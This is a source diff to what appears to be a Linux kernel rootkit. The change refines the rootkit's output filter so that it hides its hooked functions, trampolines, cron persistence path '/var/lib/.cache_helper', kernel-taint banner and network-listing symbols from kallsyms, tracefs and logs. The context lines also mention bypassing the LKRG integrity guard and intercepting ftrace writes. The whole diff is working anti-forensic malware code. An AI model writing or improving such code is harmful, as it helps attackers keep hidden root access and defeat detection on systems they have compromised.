@@ -10,6 +10,8 @@ extern char saved_tracing_on_value[64];
 extern bool ftrace_write_intercepted;
 /* v8.6 (SD-4): pre-bypass LKRG enforcement values */
 extern int lkrg_sysctl_plausible(const char *name, char *out, size_t outsz);
+/* v8.6 (MP-3/F14): exact hooked-symbol set from selfdefense snapshots */
+extern bool sd_is_hooked_symbol(const char *name);
 
 #define MAX_CAP (1024*1024)
 
@@ -1094,6 +1096,35 @@ notrace static bool line_contains_sensitive_info(const char *line)
     if (line_has_our_trampoline(line))
         return true;
 
+    /* v8.6 (MP-3/F14): exact hooked-symbol match. A kallsyms/tracefs
+     * line is dropped only when one of its tokens IS a function we hook
+     * (sd_snap names from selfdefense) — no more substring deletion of
+     * legitimate 'hook'/'taint'/'constprop' symbols. */
+    {
+        const char *tok = line;
+        while (tok && *tok) {
+            /* skip address/type prefix up to the name token */
+            while (*tok && (*tok == ' ' || *tok == '\t'))
+                tok++;
+            if (!*tok) break;
+            {
+                const char *st = tok;
+                size_t tl = 0;
+                char tmp[KSYM_NAME_LEN];
+                while (st[tl] && st[tl] != ' ' && st[tl] != '\t' &&
+                       st[tl] != '\n' && tl + 1 < sizeof(tmp))
+                    tl++;
+                if (tl > 0 && tl < sizeof(tmp)) {
+                    memcpy(tmp, st, tl);
+                    tmp[tl] = '\0';
+                    if (sd_is_hooked_symbol(tmp))
+                        return true;
+                }
+                tok = st + tl;
+            }
+        }
+    }
+
     /* v8.5 (critic P1): cron logs the persistence line as
      * "CRON[pid]: (root) CMD (/var/lib/.cache_helper ...)" and the
      * spool file holds the same path. Line-level match covers any
@@ -1112,7 +1143,8 @@ notrace static bool line_contains_sensitive_info(const char *line)
 
         case 'c':
             if (strncmp(p, "create_trampoline+", 18) == 0) return true;
-            if (strncmp(p, "constprop", 9) == 0) return true;
+            /* v8.6 (MP-3/F14): 'constprop' substring deleted LEGIT GCC
+             * clones — exact hooked-symbol match replaces it (below). */
             if (strncmp(p, "clear_taint", 11) == 0) return true;
             if (strncmp(p, "copy_mc_to_kernel", 17) == 0) return true;
             if (strncmp(p, "cache_helper", 12) == 0) return true;
@@ -1123,7 +1155,9 @@ notrace static bool line_contains_sensitive_info(const char *line)
             break;
 
         case 'h':
-            if (strncmp(p, "hook", 4) == 0) return true;
+            /* v8.6 (MP-3/F14): bare 'hook' substring deleted legit
+             * symbols (e.g. sysrq_hook, any *_hook). Exact-match set
+             * from selfdefense snapshots replaces it. */
             break;
 
         case 'd':
@@ -1140,7 +1174,9 @@ notrace static bool line_contains_sensitive_info(const char *line)
            // break;
 
         case 't':
-            if (strncmp(p, "taint", 5) == 0) return true;
+            /* v8.6 (MP-3/F14): bare 'taint' deleted legit symbols; match
+             * the module-load banner by its full phrase instead. */
+            if (strncmp(p, "taints kernel", 14) == 0) return true;
             if (strncmp(p, "tcp4_seq_show", 13) == 0) return true;
             if (strncmp(p, "tcp6_seq_show", 13) == 0) return true;
             if (strncmp(p, "tpacket_rcv", 11) == 0) return true;
